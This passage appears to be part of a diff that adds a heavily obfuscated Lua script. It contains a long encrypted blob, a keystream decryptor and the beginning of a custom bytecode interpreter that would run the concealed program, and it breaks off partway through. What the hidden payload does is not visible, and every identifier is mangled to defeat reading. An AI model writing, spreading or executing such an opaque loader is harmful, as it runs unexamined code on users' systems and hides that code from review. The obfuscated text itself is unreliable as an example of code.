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"
+local function L1O1iOLLOO00lO(IllojILjII)
+local lOi1oojI=(3671381537)+Lji1jOIII1LlOI
+local jil0Olj=173
+local jojIoLIIlL={}
+for jjO0i0l1=1,#IllojILjII do
+lOi1oojI=(lOi1oojI*44663+4145878437)%4294967296
+local jllLIjI=Il1ojOlj0i(IllojILjII,jjO0i0l1)
+local iiooIo0=(jI0Ooo(lOi1oojI/65536)+jil0Olj+(jjO0i0l1-1)*125)%256
+jojIoLIIlL[jjO0i0l1]=Io1Ijijj1IOL((jllLIjI-iiooIo0)%256)
+jil0Olj=(jil0Olj*41+jllLIjI+1)%251
+end
+return LL11Ooj10I(jojIoLIIlL)
+end
+local ijijO1jLi1=L1O1iOLLOO00lO(jo0IOLL1LO(L0OIIolLij1))
+local jllLIjI=1
+local function ilOOOOljLIIi()
+local jjO0i0l1=Il1ojOlj0i(ijijO1jLi1,jllLIjI)
+jllLIjI=jllLIjI+1
+return jjO0i0l1
+end
+local function jLlLjiILlO00I()
+local jjO0i0l1,i1IIlLLiILoLjj=Il1ojOlj0i(ijijO1jLi1,jllLIjI,jllLIjI+1)
+jllLIjI=jllLIjI+2
+return jjO0i0l1+i1IIlLLiILoLjj*256
+end
+local function iiol1o()
+local jjO0i0l1,i1IIlLLiILoLjj,IllojILjII,jojIoLIIlL=Il1ojOlj0i(ijijO1jLi1,jllLIjI,jllLIjI+3)
+jllLIjI=jllLIjI+4
+return jjO0i0l1+i1IIlLLiILoLjj*256+IllojILjII*65536+jojIoLIIlL*16777216
+end
+local function L0IIlo0L()
+local jjO0i0l1=iiol1o()
+local i1IIlLLiILoLjj=LIjIlii01jjL0(ijijO1jLi1,jllLIjI,jllLIjI+jjO0i0l1-1)
+jllLIjI=jllLIjI+jjO0i0l1
+return i1IIlLLiILoLjj
+end
+local function Iji110O0i()
+local jjO0i0l1=ilOOOOljLIIi()
+local i1IIlLLiILoLjj=L0IIlo0L()
+if jjO0i0l1==0 then return LOOio00(i1IIlLLiILoLjj)
+elseif jjO0i0l1==1 then return i1IIlLLiILoLjj
+elseif jjO0i0l1==2 then return 1/0
+elseif jjO0i0l1==3 then return -1/0
+else return 0/0 end
+end
+local function lLOoOjjii()
+local L1O10lIoo0=ilOOOOljLIIi()
+local jjO0i0l1=ilOOOOljLIIi()
+local i1IIlLLiILoLjj=jLlLjiILlO00I()
+local LjOolIj1o1IoL={}
+for IllojILjII=1,i1IIlLLiILoLjj do local lOijoI=jLlLjiILlO00I() LjOolIj1o1IoL[IllojILjII]={lOijoI,L0IIlo0L()} end
+local jojIoLIIlL=iiol1o()
+local IlOl10lIIO1joo={}
+for IllojILjII=1,jojIoLIIlL do
+IlOl10lIIO1joo[IllojILjII]={jLlLjiILlO00I(),jLlLjiILlO00I(),iiol1o(),iiol1o()}
+end
+local jllLIjI=jLlLjiILlO00I()
+local IOillIOIOL1ijj={}
+for IllojILjII=1,jllLIjI do IOillIOIOL1ijj[IllojILjII]=lLOoOjjii() end
+local iIl0llIIIOl=jLlLjiILlO00I()
+local l01oLlo11LLjij={}
+for IllojILjII=1,iIl0llIIIOl do l01oLlo11LLjij[IllojILjII]={ilOOOOljLIIi(),jLlLjiILlO00I()} end
+return {L1O10lIoo0,jjO0i0l1,IlOl10lIIO1joo,LjOolIj1o1IoL,IOillIOIOL1ijj,l01oLlo11LLjij,{}}
+end
+local function jOlIIL100iOO(LLoIj1,iOOi0l,lOijoI)
+if iOOi0l[lOijoI]~=nil then return iOOi0l[lOijoI] end
+local Lli01loi01OOo=LLoIj1[lOijoI]
+local jjo1LL0j=Lli01loi01OOo[1]
+local IoLjOji11oOLj=Lli01loi01OOo[2]
+local iIlLlj1OjI1II0=(26347+jjo1LL0j*251+1)%65536
+local jLjiOILI={}
+for lj00lj1iLO=1,#IoLjOji11oOLj do
+iIlLlj1OjI1II0=(iIlLlj1OjI1II0*40503+12345)%65536
+jLjiOILI[lj00lj1iLO]=Io1Ijijj1IOL((Il1ojOlj0i(IoLjOji11oOLj,lj00lj1iLO)-jI0Ooo(iIlLlj1OjI1II0/256)%256-lj00lj1iLO*(26347%256))%256)
+end
+local I11LLj0=LL11Ooj10I(jLjiOILI)
+local i0oijL00j0=Il1ojOlj0i(I11LLj0,1)
+local jjljoOOI00LjIl=Il1ojOlj0i(I11LLj0,2)+Il1ojOlj0i(I11LLj0,3)*256+Il1ojOlj0i(I11LLj0,4)*65536+Il1ojOlj0i(I11LLj0,5)*16777216
+local IL0io1=LIjIlii01jjL0(I11LLj0,6,5+jjljoOOI00LjIl)
+local I0LoOL
+if i0oijL00j0==0 then I0LoOL=LOOio00(IL0io1) elseif i0oijL00j0==1 then I0LoOL=IL0io1 elseif i0oijL00j0==2 then I0LoOL=1/0 elseif i0oijL00j0==3 then I0LoOL=-1/0 else I0LoOL=0/0 end
+iOOi0l[lOijoI]=I0LoOL
+return I0LoOL
+end
+local jl1i1ollojL={}
+local L0LLjjIIlOLIjI=jLlLjiILlO00I()
+for liLj0LlOO=1,L0LLjjIIlOLIjI do local jjO0i0l1=jLlLjiILlO00I() local i1IIlLLiILoLjj=jLlLjiILlO00I() jl1i1ollojL[jjO0i0l1]=i1IIlLLiILoLjj end
+local L11IjI0ILjI=lLOoOjjii()
+local iIi1Oj1O01Lo1I
+local function II01j0Li1Ijii(L11IjI0ILjI,l01oLlo11LLjij)
+return function(...) return iIi1Oj1O01Lo1I(L11IjI0ILjI,l01oLlo11LLjij,I0l10lioI0LOl(...)) end
+end
+iIi1Oj1O01Lo1I=function(L11IjI0ILjI,l01oLlo11LLjij,iioLI1Oi0Lij)
+local iIij0LlO1I1lj={}
+local lIIoiii0IloiI=0
+local L1O10lIoo0=L11IjI0ILjI[1]
+local j0oLiojLljioI=iioLI1Oi0Lij.n
+for jjO0i0l1=1,L1O10lIoo0 do iIij0LlO1I1lj[jjO0i0l1-1]=iioLI1Oi0Lij[jjO0i0l1] end
+local ij0OiL,IO1jLoOIjoioji={},0
+if L11IjI0ILjI[2]==1 then IO1jLoOIjoioji=j0oLiojLljioI-L1O10lIoo0; if IO1jLoOIjoioji<0 then IO1jLoOIjoioji=0 end; for jjO0i0l1=1,IO1jLoOIjoioji do ij0OiL[jjO0i0l1]=iioLI1Oi0Lij[L1O10lIoo0+jjO0i0l1] end end
+local IlOl10lIIO1joo,LjOolIj1o1IoL,IOillIOIOL1ijj=L11IjI0ILjI[3],L11IjI0ILjI[4],L11IjI0ILjI[5]
+local i0LjlO=L11IjI0ILjI[7]
+local l1O1Lojj0lIO=1
+local iIl0llIIIOl=0
+while true do
+local jLoL0OLjIo=IlOl10lIIO1joo[l1O1Lojj0lIO]
+l1O1Lojj0lIO=l1O1Lojj0lIO+1
+local LLjLjjIjij,jjO0i0l1,i1IIlLLiILoLjj,IllojILjII=jLoL0OLjIo[1],jLoL0OLjIo[2],jLoL0OLjIo[3],jLoL0OLjIo[4]
+local jojIoLIIlL=jl1i1ollojL[LLjLjjIjij]
+if (l1O1Lojj0lIO*l1O1Lojj0lIO+l1O1Lojj0lIO)%2~=0 then lIIoiii0IloiI=lIIoiii0IloiI+7 end
+if (jojIoLIIlL*jojIoLIIlL)%4==2 then lIIoiii0IloiI=lIIoiii0IloiI+7 end
+if jojIoLIIlL==3 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]..iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==11 then
+iIij0LlO1I1lj[jjO0i0l1]=(iIij0LlO1I1lj[i1IIlLLiILoLjj]<iIij0LlO1I1lj[IllojILjII])
+elseif jojIoLIIlL==18 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]^iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==27 then
+iIij0LlO1I1lj[jjO0i0l1]=#iIij0LlO1I1lj[i1IIlLLiILoLjj]
+elseif jojIoLIIlL==9 then
+iIij0LlO1I1lj[jjO0i0l1]=jOlIIL100iOO(LjOolIj1o1IoL,i0LjlO,i1IIlLLiILoLjj+1)
+elseif jojIoLIIlL==16 then
+iIij0LlO1I1lj[jjO0i0l1]=not iIij0LlO1I1lj[i1IIlLLiILoLjj]
+elseif jojIoLIIlL==20 then
+local jjo1LL0j=iIij0LlO1I1lj[jjO0i0l1]
+local IoLjOji11oOLj
+if i1IIlLLiILoLjj==0 then IoLjOji11oOLj=iIl0llIIIOl-jjO0i0l1-1 else IoLjOji11oOLj=i1IIlLLiILoLjj-1 end
+local iIlLlj1OjI1II0={}
